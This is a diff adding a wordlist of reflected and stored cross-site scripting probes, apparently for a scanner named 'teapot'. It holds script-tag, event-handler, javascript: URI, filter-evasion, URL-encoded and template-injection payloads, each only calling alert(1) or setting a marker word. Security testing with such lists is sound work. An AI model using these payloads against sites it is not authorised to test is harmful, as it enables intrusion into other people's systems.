@@ -1,0 +1,35 @@
+# xss: reflected and stored cross-site scripting probes.
+# Written for teapot from generic, well-known HTML and script shapes. Each
+# probe only calls alert(1) or sets a harmless marker word ("tpxss"), so a
+# hit is easy to spot in a response and nothing is sent anywhere.
+tpxss
+"tpxss
+'tpxss
+<tpxss>
+"><tpxss>
+'><tpxss>
+</tpxss>
+<script>alert(1)</script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+</script><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+"><img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<body onload=alert(1)>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+" autofocus onfocus=alert(1) x="
+' autofocus onfocus=alert(1) x='
+" onmouseover="alert(1)
+javascript:alert(1)
+JaVaScRiPt:alert(1)
+<a href="javascript:alert(1)">tpxss</a>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+&lt;script&gt;alert(1)&lt;/script&gt;
+%3Cscript%3Ealert(1)%3C/script%3E
+%253Cscript%253Ealert(1)%253C/script%253E
+${alert(1)}
+{{7*7}}
